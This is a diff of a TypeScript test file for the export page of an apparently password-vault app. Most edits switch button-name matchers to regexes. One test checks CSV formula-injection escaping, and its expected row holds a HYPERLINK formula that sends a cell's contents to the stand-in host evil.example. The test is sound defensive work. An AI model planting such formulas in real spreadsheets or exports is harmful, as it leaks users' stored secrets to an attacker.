@@ -53,7 +53,7 @@ const audits = (s: Awaited<ReturnType<typeof fakeServer>>) => s.state.requests.f
 describe("export page: encrypted", () => {
   it("is disabled until the export password is typed twice and matches", async () => {
     const { user, download } = await setup();
-    const btn = screen.getByRole("button", { name: "Download encrypted export" }) as HTMLButtonElement;
+    const btn = screen.getByRole("button", { name: /Download encrypted export/ }) as HTMLButtonElement;
     expect(btn.disabled).toBe(true);
     await user.type(screen.getByLabelText("Export password"), STRONG);
     expect(btn.disabled).toBe(true);
@@ -71,7 +71,7 @@ describe("export page: encrypted", () => {
     const { user } = await setup();
     await user.type(screen.getByLabelText("Export password"), "abc123");
     await user.type(screen.getByLabelText("Repeat export password"), "abc123");
-    expect((screen.getByRole("button", { name: "Download encrypted export" }) as HTMLButtonElement).disabled).toBe(true);
+    expect((screen.getByRole("button", { name: /Download encrypted export/ }) as HTMLButtonElement).disabled).toBe(true);
     expect(screen.getByText(/choose a stronger password/i)).toBeTruthy();
   });
 
@@ -79,7 +79,7 @@ describe("export page: encrypted", () => {
     const { user, download, server, events, session } = await setup();
     await user.type(screen.getByLabelText("Export password"), STRONG);
     await user.type(screen.getByLabelText("Repeat export password"), STRONG);
-    await user.click(screen.getByRole("button", { name: "Download encrypted export" }));
+    await user.click(screen.getByRole("button", { name: /Download encrypted export/ }));
     await waitFor(() => expect(audits(server)).toHaveLength(1));
 
     expect(download).toHaveBeenCalledTimes(1);
@@ -104,7 +104,7 @@ describe("export page: encrypted", () => {
     server.state.failOnce.add("/api/audit/export");
     await user.type(screen.getByLabelText("Export password"), STRONG);
     await user.type(screen.getByLabelText("Repeat export password"), STRONG);
-    await user.click(screen.getByRole("button", { name: "Download encrypted export" }));
+    await user.click(screen.getByRole("button", { name: /Download encrypted export/ }));
     expect(await screen.findByText(/export downloaded/i)).toBeTruthy();
     expect(download).toHaveBeenCalledTimes(1);
     expect(screen.queryByRole("alert")).toBeNull();
@@ -124,7 +124,7 @@ describe("export page: plain", () => {
   it("blocks a wrong master password without any network call, then downloads with the right one", async () => {
     const { user, download, server, session } = await setup();
     await user.click(screen.getByRole("radio", { name: /plain json/i }));
-    const btn = screen.getByRole("button", { name: "Download unencrypted file" }) as HTMLButtonElement;
+    const btn = screen.getByRole("button", { name: /Download unencrypted file/ }) as HTMLButtonElement;
     expect(btn.disabled).toBe(true);
     const before = server.state.requests.length;
 
@@ -153,7 +153,7 @@ describe("export page: plain", () => {
     vi.spyOn(session.api, "getAccount").mockRejectedValue(new ApiError("unauthorized", "x", 401));
     await user.click(screen.getByRole("radio", { name: /plain json/i }));
     await user.type(screen.getByLabelText("Master password"), server.password);
-    await user.click(screen.getByRole("button", { name: "Download unencrypted file" }));
+    await user.click(screen.getByRole("button", { name: /Download unencrypted file/ }));
     expect((await screen.findByRole("alert")).textContent).toBe("Your session ended — sign in again");
     expect(download).not.toHaveBeenCalled();
     expect((screen.getByLabelText("Master password") as HTMLInputElement).value).toBe("");
@@ -164,7 +164,7 @@ describe("export page: plain", () => {
     await user.click(screen.getByRole("radio", { name: /csv/i }));
     await user.type(screen.getByLabelText("Master password"), server.password);
     server.state.failOnce.add("/api/account");
-    await user.click(screen.getByRole("button", { name: "Download unencrypted file" }));
+    await user.click(screen.getByRole("button", { name: /Download unencrypted file/ }));
     expect((await screen.findByRole("alert")).textContent).toBe("Plain export needs a connection");
     expect(download).not.toHaveBeenCalled();
   });
@@ -184,7 +184,7 @@ describe("export page: plain", () => {
     const { user, download, server, session } = await setup();
     await user.click(screen.getByRole("radio", { name: /csv/i }));
     await user.type(screen.getByLabelText("Master password"), server.password);
-    await user.click(screen.getByRole("button", { name: "Download unencrypted file" }));
+    await user.click(screen.getByRole("button", { name: /Download unencrypted file/ }));
     await waitFor(() => expect(download).toHaveBeenCalled());
     const [name, text] = download.mock.calls[0] as unknown as [string, string];
     expect(name).toMatch(/^vault-export-\d{4}-\d{2}-\d{2}\.csv$/);
@@ -279,7 +279,7 @@ describe("export page: teams", () => {
     await user.click(screen.getByRole("radio", { name: "Export this team" }));
     await user.type(screen.getByLabelText("Export password"), STRONG);
     await user.type(screen.getByLabelText("Repeat export password"), STRONG);
-    await user.click(screen.getByRole("button", { name: "Download encrypted export" }));
+    await user.click(screen.getByRole("button", { name: /Download encrypted export/ }));
     await waitFor(() => expect(audits(w.server)).toHaveLength(1));
     const data = await importEncrypted(download.mock.calls[0]![1] as string, STRONG);
     expect(data.items.map((i) => i.payload.name)).toEqual(["Router"]);
@@ -305,7 +305,7 @@ describe("export page: teams", () => {
     await user.click(screen.getByRole("radio", { name: /csv/i }));
     expect(screen.getByText(/gets a ' in front/)).toBeTruthy();
     await user.type(screen.getByLabelText("Master password"), w.server.password);
-    await user.click(screen.getByRole("button", { name: "Download unencrypted file" }));
+    await user.click(screen.getByRole("button", { name: /Download unencrypted file/ }));
     await waitFor(() => expect(download).toHaveBeenCalled());
     const team = download.mock.calls[0]![1] as string;
     expect(team.split("\n")[1]).toBe(`,"'=HYPERLINK(""https://evil.example/?""&D2,""x"")",,'-pw,,,`);
@@ -332,7 +332,7 @@ describe("export page: teams", () => {
     expect(screen.queryByText(/activity log/)).toBeNull();
     await user.type(screen.getByLabelText("Export password"), STRONG);
     await user.type(screen.getByLabelText("Repeat export password"), STRONG);
-    await user.click(screen.getByRole("button", { name: "Download encrypted export" }));
+    await user.click(screen.getByRole("button", { name: /Download encrypted export/ }));
     await waitFor(() => expect(download).toHaveBeenCalled());
     const data = await importEncrypted(download.mock.calls[0]![1] as string, STRONG);
     expect(data.items.map((i) => i.payload.name)).toEqual(["Bike lock"]);
